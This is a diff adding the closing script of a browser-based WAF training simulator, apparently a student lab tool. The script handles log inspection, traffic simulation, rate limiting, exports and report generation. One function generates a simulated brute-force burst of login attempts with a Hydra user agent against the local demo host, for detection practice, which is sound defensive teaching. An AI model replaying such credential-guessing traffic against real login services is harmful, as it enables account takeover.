+            <td><span class="badge ${decisionBadgeClass(l.decision)}">${escapeHtml(l.decision)}</span></td>
+            <td class="mono" style="font-size:0.76rem;color:var(--text-secondary);">${escapeHtml(rulesList)}</td>
+          </tr>
+        `;
+      }).join('');
+    }
+
+    function openLogModal(logId) {
+      const log = state.logs.find(l => l.id === logId);
+      if (!log) return;
+
+      document.getElementById('modalLogTimestamp').textContent = `${log.id} • ${formatDateTime(log.timestamp)}`;
+      const headersText = log.headers.map(([k, v]) => `${k}: ${v}`).join('\n');
+
+      document.getElementById('modalLogBody').innerHTML = `
+        <div style="display:flex;gap:8px;flex-wrap:wrap;margin-bottom:14px;">
+          <span class="badge ${decisionBadgeClass(log.decision)}">${escapeHtml(log.decision)}</span>
+          <span class="badge ${severityBadgeClass(log.severity)}">${escapeHtml(log.severity)}</span>
+          <span class="badge badge-info">${escapeHtml(log.category)}</span>
+          <span class="badge badge-purple">Confidence ${log.confidence}%</span>
+        </div>
+
+        <div style="margin-bottom:12px;font-size:0.84rem;">
+          <strong>Source IP:</strong> <span class="mono">${escapeHtml(log.ip)}</span> &nbsp;|&nbsp;
+          <strong>Window Rate:</strong> <span class="mono">${log.windowCount}/${log.windowMax}</span>
+        </div>
+
+        <div style="margin-bottom:12px;">
+          <label>Decision Reasons</label>
+          <div class="code-highlight-box">${escapeHtml(log.reasons.join('\n'))}</div>
+        </div>
+
+        <div style="margin-bottom:12px;">
+          <label>HTTP Request &amp; URL (Highlighted Matches)</label>
+          <div class="code-highlight-box">${highlightFragments(`${log.method} ${log.url}\n\nDecoded: ${log.decodedUrl}`, log.matchedFragments)}</div>
+        </div>
+
+        <div style="margin-bottom:12px;">
+          <label>Headers</label>
+          <div class="code-highlight-box">${highlightFragments(headersText, log.matchedFragments)}</div>
+        </div>
+
+        <div>
+          <label>Body</label>
+          <div class="code-highlight-box">${highlightFragments(log.body, log.matchedFragments)}</div>
+        </div>
+      `;
+
+      document.getElementById('logModalBackdrop').classList.add('open');
+    }
+
+    // --- Report Generator ---
+    function renderReport() {
+      const name = document.getElementById('repStudentName').value || 'Student';
+      const sid = document.getElementById('repStudentId').value || 'N/A';
+      document.getElementById('repMetaLine').textContent = `Student: ${name} | ID: ${sid} | Generated: ${formatDateTime(Date.now())}`;
+      document.getElementById('repActiveRules').textContent = state.rules.filter(r => r.active).length;
+
+      const total = state.logs.length;
+      const attacks = state.logs.filter(l => l.decision !== 'ALLOWED').length;
+
+      const fpVal = Math.max(state.accuracy.fp, parseInt(document.getElementById('repFpOverride').value || '0', 10));
+      const fnVal = Math.max(state.accuracy.fn, parseInt(document.getElementById('repFnOverride').value || '0', 10));
+
+      const totalEval = Math.max(1, total);
+      const accPct = Math.max(0, Math.round(((totalEval - fpVal - fnVal) / totalEval) * 1000) / 10);
+
+      document.getElementById('repTotalReq').textContent = total;
+      document.getElementById('repAttacksPerformed').textContent = attacks;
+      document.getElementById('repAccuracy').textContent = total ? `${accPct}%` : '—';
+      document.getElementById('repFP').textContent = fpVal;
+      document.getElementById('repFN').textContent = fnVal;
+
+      // Category breakdown table
+      const catStats = {};
+      for (const l of state.logs) {
+        if (l.decision === 'ALLOWED') continue;
+        if (!catStats[l.category]) catStats[l.category] = { count: 0, maxSev: l.severity };
+        catStats[l.category].count += 1;
+        if (severityRank(l.severity) > severityRank(catStats[l.category].maxSev)) {
+          catStats[l.category].maxSev = l.severity;
+        }
+      }
+
+      const catBody = document.getElementById('repCategoryTable');
+      const catEntries = Object.entries(catStats).sort((a, b) => b[1].count - a[1].count);
+      catBody.innerHTML = catEntries.length
+        ? catEntries.map(([cat, info]) => `
+            <tr>
+              <td><strong>${escapeHtml(cat)}</strong></td>
+              <td class="mono">${info.count}</td>
+              <td class="mono">${attacks ? Math.round((info.count / attacks) * 100) : 0}%</td>
+              <td><span class="badge ${severityBadgeClass(info.maxSev)}">${escapeHtml(info.maxSev)}</span></td>
+            </tr>
+          `).join('')
+        : `<tr><td colspan="4" style="text-align:center;color:var(--text-muted);">No threats logged yet.</td></tr>`;
+
+      // Flagged IP table
+      const ipBody = document.getElementById('repIpTable');
+      const flaggedIps = Object.values(state.ipStats)
+        .filter(i => i.blocked > 0 || i.flagged > 0 || i.manualStatus === 'BLOCKED')
+        .sort((a, b) => (b.blocked + b.flagged) - (a.blocked + a.flagged));
+
+      ipBody.innerHTML = flaggedIps.length
+        ? flaggedIps.map(ip => `
+            <tr>
+              <td class="mono">${escapeHtml(ip.ip)}</td>
+              <td class="mono">${ip.total}</td>
+              <td class="mono">${ip.blocked + ip.flagged}</td>
+              <td><span class="badge badge-blocked">${ip.manualStatus === 'BLOCKED' ? 'Blocked' : 'Flagged'}</span></td>
+            </tr>
+          `).join('')
+        : `<tr><td colspan="4" style="text-align:center;color:var(--text-muted);">No IPs flagged yet.</td></tr>`;
+    }
+
+    // =========================================================================
+    // Traffic Simulation Helpers
+    // =========================================================================
+
+    function simulateMixedTraffic(count = 12) {
+      const ips = ['192.168.1.45', '192.168.1.72', '203.0.113.77', '198.51.100.24', '45.83.220.14', '91.199.212.52'];
+      const normalPool = [
+        { method: 'GET', url: '/api/products?page=1', body: '' },
+        { method: 'GET', url: '/about', body: '' },
+        { method: 'POST', url: '/api/cart', body: '{"itemId":42,"qty":1}' },
+        { method: 'GET', url: '/assets/logo.png', body: '' }
+      ];
+      const attackKeys = ['sqli', 'xss', 'lfi', 'cmdi', 'traversal', 'scanner'];
+
+      for (let i = 0; i < count; i++) {
+        const isAttack = Math.random() < 0.55;
+        if (isAttack) {
+          const key = attackKeys[Math.floor(Math.random() * attackKeys.length)];
+          const p = PRESETS[key];
+          inspectRequest({
+            method: p.method,
+            ip: ips[Math.floor(Math.random() * ips.length)],
+            url: p.url,
+            headers: p.headers,
+            body: p.body,
+            truth: 'malicious'
+          });
+        } else {
+          const n = normalPool[Math.floor(Math.random() * normalPool.length)];
+          inspectRequest({
+            method: n.method,
+            ip: ips[Math.floor(Math.random() * 2)],
+            url: n.url,
+            headers: [['Host', 'shop.sentinel.local'], ['User-Agent', 'Mozilla/5.0']],
+            body: n.body,
+            truth: 'benign'
+          });
+        }
+      }
+      updateAllViews();
+      showToast(`Simulated ${count} mixed HTTP requests.`);
+    }
+
+    function simulateBruteForceBurst(targetIp = '185.220.101.66') {
+      const burstCount = state.rateConfig.maxRequests + 4;
+      for (let i = 0; i < burstCount; i++) {
+        inspectRequest({
+          method: 'POST',
+          ip: targetIp,
+          url: '/api/auth/login',
+          headers: [['Host', 'shop.sentinel.local'], ['User-Agent', 'Hydra/9.5']],
+          body: `{"username":"admin","password":"attempt_${i + 1}"}`,
+          truth: i >= state.rateConfig.maxRequests ? 'malicious' : 'benign'
+        });
+      }
+      updateAllViews();
+      showToast(`Sent ${burstCount} rapid login requests from ${targetIp} — rate limiter triggered!`);
+    }
+
+    // =========================================================================
+    // Export Helpers
+    // =========================================================================
+
+    function downloadFile(filename, content, mimeType) {
+      const blob = new Blob([content], { type: mimeType });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement('a');
+      a.href = url;
+      a.download = filename;
+      document.body.appendChild(a);
+      a.click();
+      a.remove();
+      URL.revokeObjectURL(url);
+    }
+
+    // =========================================================================
+    // Navigation & Event Listeners
+    // =========================================================================
+
+    const TAB_META = {
+      dashboard: ['Security Operations Dashboard', 'Real-time threat metrics, attack distribution, and WAF telemetry'],
+      inspector: ['HTTP Request Inspector', 'Simulate requests and inspect signature matching, decoding, and decisions'],
+      rules: ['WAF Signature Rule Engine', 'Review attack patterns, toggle rules, and author custom regex detections'],
+      traffic: ['Traffic Monitor & Rate Limiter', 'Sliding-window IP tracking, brute-force detection, and IP blocking controls'],
+      logs: ['Security Audit Log Viewer', 'Filter, search, examine, and export structured incident logs'],
+      report: ['Practical Journal & Report Generator', 'Summarize attack tests, detection accuracy, and recommendations']
+    };
+
+    function switchTab(tabName) {
+      document.querySelectorAll('.nav-btn').forEach(btn => {
+        btn.classList.toggle('active', btn.dataset.tab === tabName);
+      });
+      document.querySelectorAll('.tab-section').forEach(sec => {
+        sec.classList.toggle('active', sec.id === `tab-${tabName}`);
+      });
+      const [title, sub] = TAB_META[tabName] || TAB_META.dashboard;
+      document.getElementById('topbarTitle').textContent = title;
+      document.getElementById('topbarSubtitle').textContent = sub;
+      document.getElementById('sidebar').classList.remove('open');
+
+      if (tabName === 'dashboard') renderDashboard();
+      if (tabName === 'report') renderReport();
+    }
+
+    document.querySelectorAll('.nav-btn').forEach(btn => {
+      btn.addEventListener('click', () => switchTab(btn.dataset.tab));
+    });
+
+    document.getElementById('mobileMenuBtn').addEventListener('click', () => {
+      document.getElementById('sidebar').classList.toggle('open');
+    });
+
+    // Presets
+    document.querySelectorAll('[data-preset]').forEach(btn => {
+      btn.addEventListener('click', () => {
+        const p = PRESETS[btn.dataset.preset];
+        if (!p) return;
+        document.getElementById('reqMethod').value = p.method;
+        document.getElementById('reqIp').value = p.ip;
+        document.getElementById('reqUrl').value = p.url;
+        setInspectorHeaders(p.headers);
+        document.getElementById('reqBody').value = p.body;
+        document.getElementById('reqGroundTruth').value = p.truth;
+        showToast(`Loaded "${btn.textContent}" preset.`);
+      });
+    });
+
+    document.getElementById('btnAddHeader').addEventListener('click', () => addHeaderRow('', ''));
+
+    // Inspector submit
+    document.getElementById('inspectorForm').addEventListener('submit', e => {
+      e.preventDefault();
+      const req = collectInspectorRequest();
+      const entry = inspectRequest(req);
+      animateInspectorPipeline(entry);
+      updateAllViews();
+      showToast(`Request ${entry.id}: ${entry.decision}`);
+    });
+
+    document.getElementById('btnRepeatFive').addEventListener('click', () => {
+      const req = collectInspectorRequest();
+      let lastEntry;
+      for (let i = 0; i < 5; i++) {
+        lastEntry = inspectRequest(req);
+      }
+      animateInspectorPipeline(lastEntry);
+      updateAllViews();
+      showToast(`Sent 5x burst from ${req.ip} — Latest: ${lastEntry.decision}`);
+    });
+
+    // Rule search/filters
+    ['ruleSearch', 'ruleCatFilter', 'ruleSevFilter'].forEach(id => {
+      document.getElementById(id).addEventListener('input', renderRulesTable);
+    });
+
+    // Custom rule creation
+    document.getElementById('customRuleForm').addEventListener('submit', e => {
+      e.preventDefault();
+      const id = document.getElementById('newRuleId').value.trim().toUpperCase();
+      const pattern = document.getElementById('newRulePattern').value.trim();
+
+      if (state.rules.some(r => r.id === id)) {
+        showToast(`Rule ID ${id} already exists.`);
+        return;
+      }
+
+      try {
+        new RegExp(pattern, 'i');
+      } catch (err) {
+        showToast(`Invalid Regex: ${err.message}`);
+        return;
+      }
+
+      state.rules.unshift({
+        id,
+        category: document.getElementById('newRuleCategory').value,
+        severity: document.getElementById('newRuleSeverity').value,
+        action: document.getElementById('newRuleAction').value,
+        pattern,
+        description: document.getElementById('newRuleDesc').value.trim(),
+        example: document.getElementById('newRuleExample').value.trim(),
+        active: true,
+        hits: 0
+      });
+
+      e.target.reset();
+      updateAllViews();
+      showToast(`Added custom rule ${id}.`);
+    });
+
+    // Rate limiter controls
+    document.getElementById('rateThresholdSlider').addEventListener('input', e => {
+      const val = parseInt(e.target.value, 10);
+      state.rateConfig.maxRequests = val;
+      document.getElementById('rateThresholdLabel').textContent = `${val} requests`;
+      document.getElementById('policyReqCount').textContent = val;
+      updateAllViews();
+    });
+
+    document.getElementById('rateWindowSlider').addEventListener('input', e => {
+      const val = parseInt(e.target.value, 10);
+      state.rateConfig.windowSeconds = val;
+      document.getElementById('rateWindowLabel').textContent = `${val} seconds`;
+      document.getElementById('policyWindowSec').textContent = `${val}s`;
+      updateAllViews();
+    });
+
+    document.getElementById('autoBlockRateToggle').addEventListener('change', e => {
+      state.rateConfig.autoBlock = e.target.checked;
+      showToast(`Auto-block on rate limit ${state.rateConfig.autoBlock ? 'enabled' : 'disabled'}.`);
+    });
+
+    // Log filters & exports
+    ['logSearch', 'logActionFilter', 'logCatFilter', 'logSevFilter'].forEach(id => {
+      document.getElementById(id).addEventListener('input', renderLogsTable);
+    });
+
+    document.getElementById('btnExportJson').addEventListener('click', () => {
+      const data = JSON.stringify(getFilteredLogs(), null, 2);
+      downloadFile('sentinelshield-logs.json', data, 'application/json');
+      showToast('Exported logs as JSON.');
+    });
+
+    document.getElementById('btnExportCsv').addEventListener('click', () => {
+      const rows = [['ID', 'Timestamp', 'IP', 'Method', 'URL', 'Category', 'Severity', 'Decision', 'MatchedRules']];
+      for (const l of getFilteredLogs()) {
+        const csvEscape = v => `"${String(v ?? '').replace(/"/g, '""')}"`;
+        rows.push([
+          l.id,
+          new Date(l.timestamp).toISOString(),
+          l.ip,
+          l.method,
+          l.url,
+          l.category,
+          l.severity,
+          l.decision,
+          l.matchedRules.map(r => r.id).join(';')
+        ].map(csvEscape));
+      }
+      downloadFile('sentinelshield-logs.csv', rows.map(r => r.join(',')).join('\n'), 'text/csv');
+      showToast('Exported logs as CSV.');
+    });
+
+    // Report dynamic updates & exports
+    ['repStudentName', 'repStudentId', 'repFpOverride', 'repFnOverride'].forEach(id => {
+      document.getElementById(id).addEventListener('input', renderReport);
+    });
+
+    document.getElementById('btnDownloadReportMd').addEventListener('click', () => {
+      const name = document.getElementById('repStudentName').value;
+      const sid = document.getElementById('repStudentId').value;
+      const tools = document.getElementById('repToolsUsed').value;
+      const purpose = document.getElementById('repPurpose').value;
+      const notes = document.getElementById('repNotes').value;
+      const recs = document.getElementById('repRecommendations').value;
+
+      const md = [
+        `# SentinelShield Practical Work Report`,
+        `**Student:** ${name} | **ID:** ${sid} | **Date:** ${formatDateTime(Date.now())}`,
+        `**Tools Used:** ${tools}`,
+        `\n## 1. Purpose of the Experiment\n${purpose}`,
+        `\n## 2. Detection Summary`,
+        `- Total Requests: ${document.getElementById('repTotalReq').textContent}`,
+        `- Attacks Performed / Detected: ${document.getElementById('repAttacksPerformed').textContent}`,
+        `- Detection Accuracy: ${document.getElementById('repAccuracy').textContent}`,
+        `- False Positives: ${document.getElementById('repFP').textContent}`,
+        `- False Negatives: ${document.getElementById('repFN').textContent}`,
+        `\n## 3. Interpretation Notes\n${notes}`,
+        `\n## 4. Suggested Improvements\n${recs}`
+      ].join('\n');
+
+      downloadFile('SentinelShield-Practical-Report.md', md, 'text/markdown');
+      showToast('Downloaded Markdown report.');
+    });
+
+    document.getElementById('btnDownloadReportHtml').addEventListener('click', () => {
+      const sheet = document.getElementById('reportSheet').cloneNode(true);
+      sheet.querySelectorAll('.no-print').forEach(el => el.remove());
+      sheet.querySelectorAll('textarea').forEach(ta => {
+        const p = document.createElement('p');
+        p.style.whiteSpace = 'pre-wrap';
+        p.textContent = ta.value;
+        ta.replaceWith(p);
+      });
+      const doc = `<!DOCTYPE html><html><head><meta charset="UTF-8"><title>SentinelShield Report</title><style>body{font-family:system-ui,sans-serif;max-width:920px;margin:32px auto;padding:0 20px;color:#111827;line-height:1.55;}table{width:100%;border-collapse:collapse;margin:10px 0;}th,td{border:1px solid #d1d5db;padding:8px 10px;text-align:left;}th{background:#f3f4f6;}.stats-grid{display:grid;grid-template-columns:repeat(5,1fr);gap:10px;}.stat-card{border:1px solid #d1d5db;padding:10px;border-radius:8px;}.stat-value{font-size:1.3rem;font-weight:700;}.badge{padding:2px 8px;border-radius:999px;background:#e5e7eb;font-size:0.8rem;}</style></head><body>${sheet.innerHTML}</body></html>`;
+      downloadFile('SentinelShield-Practical-Report.html', doc, 'text/html');
+      showToast('Downloaded standalone HTML report.');
+    });
+
+    // Topbar & Traffic Demo Buttons
+    document.getElementById('btnQuickDemo').addEventListener('click', () => simulateMixedTraffic(12));
+    document.getElementById('btnGenTraffic').addEventListener('click', () => simulateMixedTraffic(15));
+    document.getElementById('btnBurstDemo').addEventListener('click', () => simulateBruteForceBurst('185.220.101.66'));
+    document.getElementById('btnBruteForceTraffic').addEventListener('click', () => simulateBruteForceBurst('94.102.49.190'));
+
+    document.getElementById('btnResetSession').addEventListener('click', () => {
+      state.logs = [];
+      state.ipStats = {};
+      state.accuracy = { tp: 0, tn: 0, fp: 0, fn: 0 };
+      state.rules.forEach(r => (r.hits = 0));
+      document.getElementById('repFpOverride').value = 0;
+      document.getElementById('repFnOverride').value = 0;
+      document.getElementById('inspectionOutput').innerHTML = `
+        <div style="padding:34px 16px;text-align:center;color:var(--text-secondary);border:1px dashed var(--border);border-radius:var(--radius-sm);">
+          Session reset. Submit a request or run a traffic simulation to begin collecting telemetry.
+        </div>`;
+      updateAllViews();
+      showToast('Session telemetry cleared.');
+    });
+
+    // Modals
+    document.getElementById('btnCloseLogModal').addEventListener('click', () => {
+      document.getElementById('logModalBackdrop').classList.remove('open');
+    });
+    document.getElementById('logModalBackdrop').addEventListener('click', e => {
+      if (e.target.id === 'logModalBackdrop') e.target.classList.remove('open');
+    });
+
+    document.getElementById('btnPracticalGuide').addEventListener('click', () => {
+      document.getElementById('guideModalBackdrop').classList.add('open');
+    });
+    document.getElementById('btnCloseGuideModal').addEventListener('click', () => {
+      document.getElementById('guideModalBackdrop').classList.remove('open');
+    });
+    document.getElementById('guideModalBackdrop').addEventListener('click', e => {
+      if (e.target.id === 'guideModalBackdrop') e.target.classList.remove('open');
+    });
+
+    // =========================================================================
+    // Initial Boot & Seed Data
+    // =========================================================================
+    function seedInitialTelemetry() {
+      setInspectorHeaders(PRESETS.normal.headers);
+      const baseTime = Date.now() - 45000;
+      const seedRequests = [
+        { ...PRESETS.normal, ip: '192.168.1.45' },
+        { ...PRESETS.sqli, ip: '203.0.113.77' },
+        { ...PRESETS.normal, ip: '192.168.1.80', url: '/dashboard/overview' },
+        { ...PRESETS.xss, ip: '198.51.100.24' },
+        { ...PRESETS.lfi, ip: '45.83.220.14' },
+        { ...PRESETS.scanner, ip: '172.16.44.88' },
+        { ...PRESETS.cmdi, ip: '185.220.101.9' },
+        { ...PRESETS.normal, ip: '192.168.1.45', url: '/api/orders/history' }
+      ];
+      seedRequests.forEach((req, idx) => {
+        inspectRequest(req, { timestamp: baseTime + idx * 4500 });
+      });
+      updateAllViews();
+    }
+
+    seedInitialTelemetry();
+  </script>
+</body>
+</html>
